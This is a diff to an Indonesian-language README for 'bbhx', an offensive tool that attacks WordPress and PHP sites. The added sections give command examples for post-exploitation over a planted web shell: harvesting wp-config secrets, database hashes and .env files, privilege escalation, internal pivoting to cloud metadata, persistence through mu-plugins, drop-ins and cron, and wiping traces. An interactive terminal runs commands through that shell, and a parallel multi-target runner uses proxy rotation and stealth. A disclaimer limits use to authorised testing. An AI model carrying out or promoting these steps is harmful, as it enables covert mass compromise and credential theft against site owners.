@@ -11,7 +11,7 @@ Sejak **v3.10.0** bbhx punya dua **lane**: `wp` (WordPress: recon → vuln → s
 
 Sejak **v3.11.0** request HTTP bisa lewat **proxy** (`--proxy`, HTTP/HTTPS/SOCKS) dan **stealth** (`--stealth` / `--delay` / `--jitter` / `--rate` / `--rotate-ua`: jeda acak, batas rate, rotasi User-Agent + header browser), dan semua action dengan `--json` ngeluarin **satu dokumen JSON seragam** (`{tool, ok, action, lane, target, error, elapsed_ms, http, ...data}`) — termasuk yang gagal di tengah jalan / exit awal.
 
-> ⚠️ **Hybrid Python opener (branch `hybrid`)**: lapisan pembuka (banner, menu interaktif pilih lane, launcher) bisa jalan pakai Python 3 stdlib-only lewat `python bbhx.py` — tanpa argumen / cuma token lane (`wp` / `php2shell`) → menu di Python, lalu perintah diteruskan ke engine PHP (`bbhx.php` + `lib/*.php`) dengan `BBHX_NO_BANNER=1` biar banner gak dobel. Menu Python nanya juga **opsi lanjutan HTTP** opsional (`--proxy`, `--stealth`, `--timeout`, `--ua`; Enter = default) sebelum lanjut ke engine. `python bbhx.py doctor` ngecek kesehatan Python + engine PHP (versi PHP >= 8.1, ekstensi `curl`/`openssl`/`zip`/`simplexml`, 64-bit; `doctor --json` opsional). **`python bbhx.py swarm -f targets.txt`** = runner multi-target paralel (worker pool → engine PHP `--json` per target, `--workers`, `--retries`, `--jsonl`, `--resume`, proxy pool `--proxies` rotasi per target/attempt, auto-lane `stack` → WordPress pakai `wp`, PHP kena php2shell + Apache pakai `php2shell`, ringkasan shell/admin/vuln + rekap proxy). Perintah CLI langsung (`python bbhx.py wp -u URL scan`, `--help`, `--json`, dll.) diteruskan apa adanya ke PHP. Engine action/exploit/payload/selftest tetap 100% PHP; `python bbhx.py selftest` = 70 cek yang sama. Butuh `php` di PATH (atau set `BBHX_PHP=/path/ke/php`). Regression harness lintas-OS (stdlib-only, dummy site + logging proxy Python): `python tools/hybrid_regression.py` (26 cek).
+> ⚠️ **Hybrid Python opener (branch `hybrid`)**: lapisan pembuka (banner, menu interaktif pilih lane, launcher) bisa jalan pakai Python 3 stdlib-only lewat `python bbhx.py` — tanpa argumen / cuma token lane (`wp` / `php2shell`) → menu di Python, lalu perintah diteruskan ke engine PHP (`bbhx.php` + `lib/*.php`) dengan `BBHX_NO_BANNER=1` biar banner gak dobel. Menu Python nanya juga **opsi lanjutan HTTP** opsional (`--proxy`, `--stealth`, `--timeout`, `--ua`; Enter = default) sebelum lanjut ke engine. `python bbhx.py doctor` ngecek kesehatan Python + engine PHP (versi PHP >= 8.1, ekstensi `curl`/`openssl`/`zip`/`simplexml`, 64-bit; `doctor --json` opsional). **`python bbhx.py swarm -f targets.txt`** = runner multi-target paralel (worker pool → engine PHP `--json` per target, `--workers`, `--retries`, `--jsonl`, `--resume`, proxy pool `--proxies` rotasi per target/attempt, auto-lane `stack` → WordPress pakai `wp`, PHP kena php2shell + Apache pakai `php2shell`, ringkasan shell/admin/vuln + rekap proxy). **`python bbhx.py tty -u URL [--shell URL]`** = terminal interaktif Python lewat HTTP shell (cwd persisten, history, upload/download, auto-reconnect). Post-exploit shell v4 + CLI: `harvest`, `privesc`, `pivot`, `persist` (mu-plugin + drop-in + `.user.ini` + cron), `cleanup`/`wipe --force` (hapus jejak + shell). Perintah CLI langsung (`python bbhx.py wp -u URL scan`, `--help`, `--json`, dll.) diteruskan apa adanya ke PHP. Engine action/exploit/payload/selftest tetap 100% PHP; `python bbhx.py selftest` = 76 cek yang sama. Butuh `php` di PATH (atau set `BBHX_PHP=/path/ke/php`). Regression harness lintas-OS (stdlib-only, dummy site + logging proxy Python + dummy shell tty + `php -S` payload): `python tools/hybrid_regression.py` (38 cek).
 >
 > ⚠️ **Disclaimer legal**
 > Tool ini cuma buat **edukasi** dan **pengujian ke sistem yang lo punya sendiri atau yang lo punya izin tertulis buat dites** (lab lokal, CTF, bug bounty dengan scope jelas, atau engagement pentest resmi).
@@ -473,11 +473,12 @@ php bbhx.php -u <url-target> [action] [options]    # kompatibel lama (lane auto)
 python bbhx.py                                     # menu interaktif Python
 python bbhx.py wp                                  # menu lane wp
 python bbhx.py wp -u <url-target> scan             # CLI langsung diterusin ke PHP
-python bbhx.py selftest                            # 70 cek selftest engine PHP
+python bbhx.py selftest                            # 76 cek selftest engine PHP
 python bbhx.py doctor                              # cek Python + PHP >= 8.1 + ekstensi + 64-bit
 python bbhx.py swarm -f targets.txt -a auto --workers 8 --jsonl hasil.jsonl   # multi-target paralel + resume
 python bbhx.py swarm -f targets.txt --proxies proxies.txt --retries 2        # proxy pool rotasi + retry
-python tools/hybrid_regression.py                  # regression hybrid (26 cek, dummy proxy + menu + swarm)
+python bbhx.py tty -u http://target --shell http://target/bbhx.php           # terminal interaktif lewat shell v4
+python tools/hybrid_regression.py                  # regression hybrid (38 cek: proxy/menu/swarm/post-exploit/tty)
 ```
 
 Contoh `swarm` (runner multi-target di Python):
@@ -495,6 +496,32 @@ python bbhx.py swarm -f targets.txt --proxies proxies.txt --retries 2 --jsonl ha
 - `--jsonl FILE`: satu baris JSON per target (`{target, lane, action, ok, exit, proxy, error, elapsed_ms, attempts, attempt_history, engine, stack_decision?, fallback_from?}`); `--resume` skip target yang sudah `ok=true` di file itu (append), yang gagal dicoba lagi.
 - `--proxies FILE` / `--proxy URL`: proxy pool; target ke-i attempt ke-k pakai proxy `proxies[(i+k-1) % n]` (rotasi per target + per attempt).
 - Ringkasan akhir: `diproses/ok/gagal/skip`, daftar shell URL, akun admin yang dibuat (`wpadmin`/`wp2shell`), target dengan hit vuln, dan rekap pemakaian proxy (`ok`/`gagal`/`attempt` per proxy). Exit 0 kalau semua target yang diproses ok (atau semua di-skip), 1 kalau ada yang gagal / argumen salah.
+
+Contoh post-exploit (lane wp, butuh shell v4 — payload baru otomatis dipakai setelah `shell`/`upgrade`):
+
+```bash
+php bbhx.php wp -u <url> harvest                               # wp-config + DB hash/option + .env/.git/key/backup/log + env
+php bbhx.php wp -u <url> privesc                               # sudo/SUID/caps/cron/docker/shadow/wp-config writable
+php bbhx.php wp -u <url> pivot --hosts 10.0.0.5 --ports 80,443  # portscan loopback/gateway + banner + metadata cloud
+php bbhx.php wp -u <url> persist --op mu,dropin,ini,cron       # mu-plugin + advanced-cache.php + .user.ini + cron (file asing gak ditimpa)
+php bbhx.php wp -u <url> cleanup --force [--paths f1,f2]       # hapus persist + restore wp-config + user bbhx*/wp_svc* + komentar bbhx*
+php bbhx.php wp -u <url> wipe --force                          # cleanup + hapus file shell sendiri
+```
+
+- Aksi shell v4 baru: `harvest`, `privesc`, `pivot`, `persist[&m=..][&f=..]`, `cleanup&confirm=1[&x=..]`, `wipe&confirm=1[&x=..]` (cleanup/wipe wajib `confirm=1`; CLI `--force` yang ngirim).
+- `--op` = mode persist (default `mu,dropin,ini,cron`; `--dir PATH` = path mu-plugin custom), `--hosts`/`--ports`/`--no-meta` buat pivot, `--paths` = file ekstra yang dihapus cleanup/wipe. Mu-plugin custom (`persist --dir`) gak ketebak cleanup otomatis — masukin path-nya ke `--paths` kalau mau ikut dihapus.
+- Hasil JSON seragam: `harvest`, `privesc`, `pivot`, `persist`, `cleanup`, `wipe` (masing-masing punya field `ok` + data; `cleanup`/`wipe` tanpa `--force` → exit 1).
+
+Contoh `tty` (terminal interaktif Python lewat HTTP shell v4):
+
+```bash
+python bbhx.py tty -u http://target --shell http://target/bbhx.php   # atau tanpa --shell: ambil shell.url dari state
+python bbhx.py tty -u http://target --cmd "whoami"                   # non-interaktif: satu command lalu keluar
+```
+
+- Builtin: `cd DIR` (persisten, `cd -`), `pwd`, `download REMOTE [LOCAL]`, `upload LOCAL [REMOTE_DIR]`, `history`, `clear`/`cls`, `help`, `exit`/`quit`, `reconnect`. Perintah lain dikirim mentah ke shell (`?bbhx=cmd&c=..&cwd=..`).
+- History default `~/.bbhx_tty_history` (`--history FILE`, `''` = matiin), line editor raw pakai `msvcrt`/`termios` (fallback `input()` bila stdin bukan TTY atau `--no-raw`), retry koneksi `--retries`/`--timeout`, `--os auto|posix|win` buat resolve cwd.
+- Shell URL: `--shell URL`, atau state engine `<temp>/bbhx_state_<md5(base)>.json` field `shell.url` (dibikin action `shell`/`upgrade`/`auto`); `--key` opsional.
 
 - `action` default = `scan` (lane `wp`) / `php2shell` (lane `php2shell`).
 - Tanpa argumen (atau cuma `--no-color`/`--debug`, atau cuma token lane `wp` / `php2shell`) → **menu interaktif**: banner → kotak `PILIH LANE` (`[1] WP` / `[2] PHP2SHELL`) → prompt URL → menu action (WP) atau mode `probe`/`exploit`/`blind` (PHP2SHELL) → prompt opsi → jalan.
@@ -1247,9 +1274,9 @@ Sejak **v2.5.0** koden di-split (sebelumnya monolith `bbhx.php` ~2567 baris):
 ```
 bbhx/
 ├─ bbhx.py             # hybrid (opsional): launcher Python — banner + menu interaktif lane, lalu exec engine PHP (BBHX_NO_BANNER=1)
-├─ bbhxlib/            # hybrid (opsional): core.py (tema output), menu.py (port lib/menu.php + opsi lanjutan HTTP), doctor.py (cek kesehatan), swarm.py (multi-target paralel + proxy pool + resume), __init__.py — stdlib-only
+├─ bbhxlib/            # hybrid (opsional): core.py (tema output), menu.py (port lib/menu.php + opsi lanjutan HTTP), doctor.py (cek kesehatan), swarm.py (multi-target paralel + proxy pool + resume), tty.py (terminal interaktif lewat HTTP shell v4), __init__.py — stdlib-only
 ├─ tools/
-│  └─ hybrid_regression.py  # regression hybrid lintas-OS: selftest, doctor, JSON, dummy proxy/stealth, menu pipe, swarm
+│  └─ hybrid_regression.py  # regression hybrid lintas-OS: selftest, doctor, JSON, dummy proxy/stealth, menu pipe, swarm, post-exploit, tty
 ├─ docs/
 │  └─ IDEAS.md         # daftar ide pengembangan "biar galak" + status
 ├─ bbhx.php            # entry: globals + require lib/*.php + parse args + lane token (wp|php2shell) + menu interaktif + dispatch
